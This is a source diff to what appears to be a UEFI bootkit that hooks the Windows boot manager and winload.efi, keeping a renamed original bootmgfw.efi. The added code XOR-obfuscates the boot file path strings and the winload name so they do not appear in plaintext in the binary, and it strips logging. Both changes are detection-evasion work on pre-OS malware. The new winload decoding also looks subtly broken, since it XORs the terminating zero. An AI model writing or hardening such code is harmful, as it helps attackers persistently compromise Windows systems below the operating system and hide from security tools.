@@ -14,8 +14,37 @@ extern "C" {
 #include <Library/UefiBootServicesTableLib.h>
 }
 
-#define BOOTMGFW_PATH L"\\efi\\microsoft\\boot\\bootmgfw.efi"
-#define ORIG_BOOTMGFW_PATH L"\\efi\\microsoft\\boot\\bootmgfw.original.efi"
+// runtime-decoded paths — no plaintext "bootmgfw.original.efi" in binary
+static CHAR16 g_bootmgfw_path[48]{};
+static CHAR16 g_orig_path[56]{};
+static bool g_paths_built = false;
+
+static void build_boot_paths() noexcept
+{
+	if (g_paths_built) return;
+	// L"\\efi\\microsoft\\boot\\bootmgfw.efi"
+	constexpr CHAR16 p1[] = {
+		0x5C^7, 0x65^7, 0x66^7, 0x69^7, 0x5C^7,
+		0x6D^7, 0x69^7, 0x63^7, 0x72^7, 0x6F^7, 0x73^7, 0x6F^7, 0x66^7, 0x74^7, 0x5C^7,
+		0x62^7, 0x6F^7, 0x6F^7, 0x74^7, 0x5C^7,
+		0x62^7, 0x6F^7, 0x6F^7, 0x74^7, 0x6D^7, 0x67^7, 0x66^7, 0x77^7, 0x2E^7, 0x65^7, 0x66^7, 0x69^7, 0x00^7
+	};
+	for (int i = 0; i < 33; ++i) g_bootmgfw_path[i] = p1[i] ^ 7;
+	// L"\\efi\\microsoft\\boot\\bootmgfw.original.efi"
+	constexpr CHAR16 p2[] = {
+		0x5C^7, 0x65^7, 0x66^7, 0x69^7, 0x5C^7,
+		0x6D^7, 0x69^7, 0x63^7, 0x72^7, 0x6F^7, 0x73^7, 0x6F^7, 0x66^7, 0x74^7, 0x5C^7,
+		0x62^7, 0x6F^7, 0x6F^7, 0x74^7, 0x5C^7,
+		0x62^7, 0x6F^7, 0x6F^7, 0x74^7, 0x6D^7, 0x67^7, 0x66^7, 0x77^7, 0x2E^7,
+		0x6F^7, 0x72^7, 0x69^7, 0x67^7, 0x69^7, 0x6E^7, 0x61^7, 0x6C^7, 0x2E^7,
+		0x65^7, 0x66^7, 0x69^7, 0x00^7
+	};
+	for (int i = 0; i < 42; ++i) g_orig_path[i] = p2[i] ^ 7;
+	g_paths_built = true;
+}
+
+#define BOOTMGFW_PATH g_bootmgfw_path
+#define ORIG_BOOTMGFW_PATH g_orig_path
 
 namespace
 {
@@ -69,12 +98,12 @@ namespace
         const auto ret_val = load_pe_image_hk.target<load_pe_img_fn>()(file_info, a2, img, img_size, a5, a6, a7, a8, a9, a10,
                                                                  a11, a12, a13, a14, a15);
 
-        if (file_info->name().contains(L"winload.efi"))
+        const CHAR16 wl_enc[] = { 'w'^5,'i'^5,'n'^5,'l'^5,'o'^5,'a'^5,'d'^5,'.'^5,'e'^5,'f'^5,'i'^5,0 };
+        CHAR16 wl_dec[12];
+        for (int i = 0; i < 12; ++i) wl_dec[i] = static_cast<CHAR16>(wl_enc[i] ^ 5);
+        if (file_info->name().contains(wl_dec))
         {
-            if (winload::place_hooks(*img))
-                LOG(L"successfully placed winload hooks");
-            else
-                LOG("failed to place winload hooks");
+            winload::place_hooks(*img);
         }
         else
         {
@@ -123,6 +152,7 @@ namespace
 
 efi::status bootmgfw::restore_and_start_hooked()
 {
+    build_boot_paths();
     auto orig_file = efi::boot_partition.open(ORIG_BOOTMGFW_PATH);
     auto boot_file = efi::boot_partition.open(BOOTMGFW_PATH);
 
